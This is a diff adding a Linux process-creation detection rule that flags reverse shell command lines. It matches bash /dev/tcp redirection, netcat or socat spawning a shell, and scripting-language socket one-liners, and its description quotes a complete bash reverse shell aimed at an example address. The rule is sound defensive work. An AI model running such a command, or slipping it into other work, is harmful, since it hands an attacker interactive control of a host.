@@ -1,0 +1,31 @@
+title: Reverse Shell Command
+id: d529384e-5b48-55a5-b5e4-233cc2405476
+status: experimental
+description: A command line ties a shell's input and output to a network connection - bash's /dev/tcp or /dev/udp with a redirection of the shell's streams (`bash -i >& /dev/tcp/203.0.113.5/4444 0>&1`), netcat or ncat with -e or -c and a shell, socat with exec or system, or the usual Python, Perl, PHP and Ruby one-liners that open a socket and run a shell on it. Attackers use these to get an interactive shell back from a host where they can run one command. A bare `echo > /dev/tcp/host/port`, as health checks use, is left out.
+author: rust-soc
+date: 2026-12-07
+references:
+  - https://attack.mitre.org/techniques/T1059/004/
+tags:
+  - attack.execution
+  - attack.t1059.004
+  - attack.command_and_control
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  dev_tcp:
+    CommandLine|re: '/dev/(tcp|udp)/[^/\s]+/\d+'
+  # The shell's streams go to the socket: `>&`, `0>&1`, `<&196`, `-i`.
+  streams:
+    CommandLine|re: '([<>]&\s*\d|>&\s*/dev/|\s-i\s)'
+  netcat:
+    CommandLine|re: '(^|[\s;&|(/])(nc|ncat|netcat|nc\.traditional|nc\.openbsd)\s([^;|&]*\s)?-[ec]\s*(\S*/)?(ba|da|z|k|a)?sh\b'
+  socat:
+    CommandLine|re: '(^|[\s;&|(/])socat\s[^;|&]*(exec|system):[^;|&]*(ba|da|z|k|a)?sh\b'
+  scripts:
+    CommandLine|re: '(?i)(^|[\s/])(python[0-9.]*|perl|php[0-9.]*|ruby)\s[^\n]*(socket|fsockopen|TCPSocket)[^\n]*(dup2|pty\.spawn|exec|spawn|popen|system)'
+  condition: (dev_tcp and streams) or netcat or socat or scripts
+falsepositives:
+  - Penetration tests and red-team exercises
+level: high
